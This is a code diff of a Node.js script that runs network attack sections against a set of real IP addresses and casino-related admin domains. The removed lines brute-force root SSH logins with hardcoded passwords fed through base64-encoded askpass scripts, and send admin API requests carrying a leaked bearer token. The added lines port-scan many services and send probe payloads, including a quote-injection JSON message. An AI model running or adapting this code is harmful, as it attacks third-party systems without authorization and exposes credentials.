@@ -14,70 +14,68 @@ function run(cmd, timeout = 120000) {
 const L = [];
 function sec(t, cmd, timeout) { L.push('===== ' + t); L.push(run(cmd, timeout)); }
 
-sec('HOST', 'id; hostname; date -u; curl -s -m 8 https://api.ipify.org; echo; curl -s -m 8 https://ipinfo.io/ip; echo');
+sec('HOST', 'id; hostname; date -u; curl -s -m 8 https://api.ipify.org; echo');
 
-const MAP = `python3 - <<'PY'
-import socket, time, concurrent.futures as cf
-hosts22=["46.101.15.209","46.101.31.234","144.126.237.166","143.110.165.26","64.227.39.155","139.59.165.210","64.227.43.52","209.97.141.21","46.101.88.160","134.209.191.49","104.248.162.220","157.245.33.107","134.209.18.81","134.122.105.236","138.68.136.208","46.101.27.163","165.232.34.172","142.93.41.32","188.166.168.221","164.90.234.12","209.97.128.154","138.68.183.78","143.198.151.43"]
-targets=[(h,22) for h in hosts22]+[(h,80) for h in hosts22]+[("46.101.15.209",8080),("46.101.31.234",8080),("46.101.88.160",8443),("188.166.168.221",8443),("164.90.234.12",8443),("209.97.128.154",8443),("138.68.183.78",8443)]
+const SCAN = `python3 - <<'PY'
+import socket, time, concurrent.futures as cf, json
+hosts=["46.101.15.209","46.101.31.234","157.245.33.107","104.248.162.220"]
+ports=[21,22,80,443,2222,3000,3306,5000,5432,5672,6379,8000,8001,8080,8081,8082,8089,8090,8443,8880,8888,9000,9001,9090,9091,9200,9443,10000,11211,12443,13306,15672,27017,33060]
+targets=[(h,p) for h in hosts for p in ports]
 def one(a):
-    host,port=a
-    t=time.time(); s=socket.socket(); s.settimeout(6)
+    h,p=a
+    t=time.time(); s=socket.socket(); s.settimeout(5)
     try:
-        s.connect((host,port)); dt=time.time()-t
-        out=f"{host}:{port} OPEN {dt:.2f}s"
+        s.connect((h,p)); dt=time.time()-t
+        out=f"{h}:{p} OPEN {dt:.2f}s"
         try:
-            s.settimeout(4)
-            if port in (80,8080):
+            s.settimeout(3)
+            if p in (80,8080,8081,8089,8000,8001,8888,9000,9090,3000,5000,9200,10000,8443):
                 s.sendall(b"GET / HTTP/1.0\\r\\nHost: admin.celsiuscasino.com\\r\\nConnection: close\\r\\n\\r\\n")
-            b=s.recv(160)
-            out+=f" banner={b[:100]!r}"
-        except Exception as e:
-            out+=f" nobanner"
+            b=s.recv(120)
+            out+=f" banner={b[:80]!r}"
+        except Exception:
+            out+=" nobanner"
         return out
-    except Exception as e:
-        return f"{host}:{port} FAIL {e}"
+    except Exception:
+        return None
     finally:
         s.close()
-with cf.ThreadPoolExecutor(max_workers=24) as ex:
-    for r in ex.map(one, targets): print(r, flush=True)
+with cf.ThreadPoolExecutor(max_workers=40) as ex:
+    for r in ex.map(one, targets):
+        if r: print(r, flush=True)
+print("SCAN_DONE")
 PY`;
-sec('TCPMAP', MAP, 150000);
+sec('PORTSCAN', SCAN, 200000);
 
-const askB = Buffer.from('#!/bin/bash\nprintf \'%s\\n\' \'API_password_123CwC\'\n').toString('base64');
-const askA = Buffer.from('#!/bin/bash\nprintf \'%s\\n\' \'y$13$MehUtw.W3H4Q3lH.C0rRIeCAEtrFfRzxOY.VMQ\'\n').toString('base64');
-const SSHMAP = `echo '${askB}' | base64 -d > /tmp/askb.sh; chmod +x /tmp/askb.sh
-echo '${askA}' | base64 -d > /tmp/aska.sh; chmod +x /tmp/aska.sh
-mapfile -t OPEN < <(python3 - <<'PY'
-import socket, concurrent.futures as cf
-hosts=["46.101.15.209","46.101.31.234","144.126.237.166","143.110.165.26","64.227.39.155","139.59.165.210","64.227.43.52","209.97.141.21","46.101.88.160","134.209.191.49","104.248.162.220","157.245.33.107","134.209.18.81","134.122.105.236","138.68.136.208","46.101.27.163","165.232.34.172","142.93.41.32","188.166.168.221","164.90.234.12","209.97.128.154","138.68.183.78","143.198.151.43"]
-def one(h):
-    s=socket.socket(); s.settimeout(5)
-    try:
-        s.connect((h,22)); return h
-    except Exception: return None
-    finally: s.close()
-with cf.ThreadPoolExecutor(max_workers=16) as ex:
-    for r in ex.map(one, hosts):
-        if r: print(r)
-PY
-)
-echo "SSH_OPEN_COUNT \${#OPEN[@]}"
-if [ \${#OPEN[@]} -eq 0 ]; then echo NO_SSH_HOSTS; fi
-for h in "\${OPEN[@]}"; do
-  for k in b a; do
-    echo "--- ssh $h key=$k"
-    SSH_ASKPASS=/tmp/ask\${k}.sh SSH_ASKPASS_REQUIRE=force DISPLAY=:0 setsid -w ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PreferredAuthentications=password -o PubkeyAuthentication=no -o NumberOfPasswordPrompts=1 -o ConnectTimeout=10 root@\$h 'id; hostname; date -u; curl -s -m 6 ifconfig.me; echo; docker ps --format "{{.Names}} {{.Image}}" 2>/dev/null | head' 2>&1 | tail -12
-  done
-done`;
-sec('SSH_ALL', SSHMAP, 300000);
-
-sec('CF_FROM_RUNNER', `UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36'
-for u in "https://api2x.zzcels30607.com/api/get-site-load" "https://zz28908b.zzcels30607.com/admin-api/default" "https://adm25012.zzcels30607.com/index.phpadmin-api/transactions?per-page=2" "https://add17wert.com/index.phpadmin-api/transactions?per-page=2"; do
-  echo "--- $u"
-  curl -s -m 15 -A "$UA" -o /tmp/cfr -w "code=%{http_code} size=%{size_download}\\n" -H "Authorization: Bearer VSndSVZBMQ8PtLmprbSUNrZMzC3siRBn" "$u" 2>&1
-  head -c 180 /tmp/cfr 2>/dev/null; echo
-done`, 120000);
+const SOCK = `python3 - <<'PY'
+import socket, json, time
+def probe(host,port,payloads,wait=4):
+    for name,data in payloads:
+        try:
+            s=socket.socket(); s.settimeout(6); s.connect((host,port)); s.settimeout(wait)
+            if data: s.sendall(data)
+            chunks=[]
+            t=time.time()
+            try:
+                while time.time()-t<wait:
+                    b=s.recv(4096)
+                    if not b: break
+                    chunks.append(b)
+            except Exception: pass
+            s.close()
+            out=b''.join(chunks)
+            print(f"{host}:{port} [{name}] sent={len(data or b'')} recv={len(out)} {out[:300]!r}", flush=True)
+        except Exception as e:
+            print(f"{host}:{port} [{name}] ERR {e}", flush=True)
+P=[("bare",None),
+   ("json-identify", json.dumps({"type":"identify","id":"1","auth_key":"test"}).encode()),
+   ("json-identify2", json.dumps({"type":"identify","id":"1','x":"y","auth_key":"test"}).encode()),
+   ("http", b"GET / HTTP/1.0\\r\\nHost: x\\r\\n\\r\\n"),
+   ("socketio", b"GET /socket.io/?EIO=4&transport=polling HTTP/1.0\\r\\nHost: x\\r\\n\\r\\n")]
+probe("46.101.15.209",8880,P,4)
+probe("46.101.15.209",8080,[("http",P[3][1])],4)
+PY`;
+sec('SOCKPROBE', SOCK, 120000);
 
 console.log('ZZOUT_START');
 console.log(L.join('\n'));
